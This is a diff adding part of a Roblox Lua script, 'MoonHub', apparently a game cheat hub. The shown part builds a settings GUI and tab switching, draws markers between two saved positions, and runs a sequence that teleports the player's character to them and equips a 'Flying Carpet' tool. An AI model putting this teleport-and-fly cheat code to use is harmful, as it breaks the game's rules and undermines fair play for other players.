+			TweenService:Create(SliderKnob, TweenInfo.new(0.1), {Position = UDim2.new(relativeX, -9, 0.5, -9)}):Play()
+			ValueLabel.Text = tostring(value)
+			
+			if callback then callback(value) end
+		end
+	end)
+	
+	return SliderFrame
+end
+
+-- Settings Title
+local SettingsTitle = Instance.new("TextLabel")
+SettingsTitle.Size = UDim2.new(1, 0, 0, 20)
+SettingsTitle.BackgroundTransparency = 1
+SettingsTitle.Text = "⚙ Visual & Flight Settings"
+SettingsTitle.TextSize = 12
+SettingsTitle.Font = Enum.Font.GothamBold
+SettingsTitle.TextColor3 = Color3.fromRGB(180, 160, 220)
+SettingsTitle.TextXAlignment = Enum.TextXAlignment.Left
+SettingsTitle.Parent = SettingsPage
+
+-- Line Thickness Slider
+CreateSlider(SettingsPage, 25, "Line Thickness", 0.2, 3, Settings.LineThickness, function(value)
+	Settings.LineThickness = value
+	UpdateVisuals()
+end)
+
+-- Point Size Slider
+CreateSlider(SettingsPage, 80, "Point Size", 0.5, 4, Settings.PointSize, function(value)
+	Settings.PointSize = value
+	UpdateVisuals()
+end)
+
+-- Fly Speed Slider
+CreateSlider(SettingsPage, 135, "Fly Speed", 10, 150, Settings.FlySpeed, function(value)
+	Settings.FlySpeed = value
+end)
+
+-- Teleport Delay Slider
+CreateSlider(SettingsPage, 190, "Teleport Delay (sec)", 0.1, 3, Settings.TeleportDelay, function(value)
+	Settings.TeleportDelay = value
+end)
+
+-- // TAB SWITCHING // --
+local function UpdateTabButtons()
+	local tabs = {
+		{btn = MainTabBtn, id = "main"},
+		{btn = ConfigsTabBtn, id = "configs"},
+		{btn = SettingsTabBtn, id = "settings"}
+	}
+	
+	for _, tab in ipairs(tabs) do
+		if tab.id == CurrentTab then
+			TweenService:Create(tab.btn, TweenInfo.new(0.2), {
+				BackgroundColor3 = Color3.fromRGB(138, 43, 226),
+				BackgroundTransparency = 0
+			}):Play()
+		else
+			TweenService:Create(tab.btn, TweenInfo.new(0.2), {
+				BackgroundColor3 = Color3.fromRGB(35, 20, 55),
+				BackgroundTransparency = 0.5
+			}):Play()
+		end
+	end
+end
+
+MainTabBtn.MouseButton1Click:Connect(function()
+	CurrentTab = "main"
+	MainPage.Visible = true
+	ConfigsPage.Visible = false
+	SettingsPage.Visible = false
+	UpdateTabButtons()
+end)
+
+ConfigsTabBtn.MouseButton1Click:Connect(function()
+	CurrentTab = "configs"
+	MainPage.Visible = false
+	ConfigsPage.Visible = true
+	SettingsPage.Visible = false
+	UpdateTabButtons()
+	RefreshConfigsList()
+end)
+
+SettingsTabBtn.MouseButton1Click:Connect(function()
+	CurrentTab = "settings"
+	MainPage.Visible = false
+	ConfigsPage.Visible = false
+	SettingsPage.Visible = true
+	UpdateTabButtons()
+end)
+
+CloseBtn.MouseButton1Click:Connect(function()
+	StopFly()
+	MoonHubUI:Destroy()
+	if VisualFolder then VisualFolder:Destroy() end
+end)
+
+-- // VISUAL FUNCTIONS // --
+function UpdateVisuals()
+	VisualFolder:ClearAllChildren()
+	local validPoints = {}
+	
+	-- Create Real Points
+	for i = 1, 2 do
+		if SavedPositions[i] then
+			local Point = Instance.new("Part")
+			Point.Name = "Point_" .. i
+			Point.Anchored = true
+			Point.CanCollide = false
+			Point.CastShadow = false
+			Point.Shape = Enum.PartType.Ball
+			Point.Material = Enum.Material.Neon
+			Point.Color = Settings.PointColor
+			Point.Size = Vector3.new(Settings.PointSize, Settings.PointSize, Settings.PointSize)
+			Point.Position = SavedPositions[i]
+			Point.Parent = VisualFolder
+			
+			local BB = Instance.new("BillboardGui")
+			BB.Adornee = Point
+			BB.Size = UDim2.new(0, 55, 0, 28)
+			BB.StudsOffset = Vector3.new(0, 2.5, 0)
+			BB.AlwaysOnTop = true
+			BB.Parent = Point
+			
+			local Lbl = Instance.new("TextLabel")
+			Lbl.Size = UDim2.new(1, 0, 1, 0)
+			Lbl.BackgroundColor3 = Color3.fromRGB(40, 25, 65)
+			Lbl.BackgroundTransparency = 0.2
+			Lbl.Text = "📍 P" .. i
+			Lbl.TextColor3 = Color3.new(1, 1, 1)
+			Lbl.Font = Enum.Font.GothamBlack
+			Lbl.TextSize = 11
+			Lbl.Parent = BB
+			
+			local LblCorner = Instance.new("UICorner")
+			LblCorner.CornerRadius = UDim.new(0, 6)
+			LblCorner.Parent = Lbl
+			
+			table.insert(validPoints, SavedPositions[i])
+		end
+	end
+	
+	-- Real Line
+	if #validPoints == 2 then
+		local p1, p2 = validPoints[1], validPoints[2]
+		local distance = (p1 - p2).Magnitude
+		
+		local Line = Instance.new("Part")
+		Line.Name = "ConnectionLine"
+		Line.Anchored = true
+		Line.CanCollide = false
+		Line.CastShadow = false
+		Line.Material = Enum.Material.Neon
+		Line.Color = Settings.LineColor
+		Line.Size = Vector3.new(Settings.LineThickness, Settings.LineThickness, distance)
+		Line.CFrame = CFrame.lookAt(p1, p2) * CFrame.new(0, 0, -distance/2)
+		Line.Parent = VisualFolder
+	end
+end
+
+-- // START SEQUENCE // --
+local function StartSequence()
+	local hasAnyPos = SavedPositions[1] or SavedPositions[2]
+	
+	if not hasAnyPos then
+		StatusLabel.Text = "❌ No positions saved!"
+		StatusLabel.TextColor3 = Color3.fromRGB(200, 80, 80)
+		task.wait(1.5)
+		StatusLabel.Text = "⏳ Waiting for positions..."
+		StatusLabel.TextColor3 = Color3.fromRGB(120, 100, 150)
+		return
+	end
+	
+	StatusLabel.Text = "🚀 Running sequence..."
+	StatusLabel.TextColor3 = Color3.fromRGB(100, 200, 150)
+	
+	local Char = LocalPlayer.Character
+	if Char and Char:FindFirstChild("HumanoidRootPart") then
+		for i = 1, 2 do
+			if SavedPositions[i] then
+				Char.HumanoidRootPart.CFrame = CFrame.new(SavedPositions[i])
+				task.wait(Settings.TeleportDelay)
+			end
+		end
+		
+		-- Equip Flying Carpet
+		local ToolName = "Flying Carpet"
+		local Tool = LocalPlayer.Backpack:FindFirstChild(ToolName)
+		if Tool then
+			local Humanoid = Char:FindFirstChild("Humanoid")
+			if Humanoid then
+				Humanoid:EquipTool(Tool)
+			end
+		end
+		
+		pcall(function()
+			StarterGui:SetCore("SendNotification", {
+				Title = "MoonHub",
+				Text = "Sequence Complete!",
+				Duration = 2
+			})
+		end)
+	end
+	
+	task.wait(1)
+	StatusLabel.Text = "✓ Sequence complete!"
+	StatusLabel.TextColor3 = Color3.fromRGB(100, 200, 150)
+	task.wait(1.5)
+	StatusLabel.Text = "⏳ Waiting for positions..."
+	StatusLabel.TextColor3 = Color3.fromRGB(120, 100, 150)
+end
+
+StartBtn.MouseButton1Click:Connect(function()
+	Ripple(StartBtn)
+	StartSequence()
+end)
+
+ProximityPromptService.PromptButtonHoldEnded:Connect(function(Prompt, PlayerWhoTriggered)
+	if PlayerWhoTriggered == LocalPlayer then
+		StartSequence()
+	end
+end)
+
+-- Initial refresh
+RefreshConfigsList()
+
+-- Cleanup on close
+game:BindToClose(function()
+	StopFly()
+	if VisualFolder then VisualFolder:Destroy() end
+end)
+
+-- Track flying state for stop button
+RunService.Heartbeat:Connect(function()
+	if IsFlying then
+		StopFlyBtn.Visible = true
+	end
+end)
+
+print("MoonHub v2.0 loaded! 🌙")
+print("New feature: 🛫 Auto Fly & Set positions from configs!")
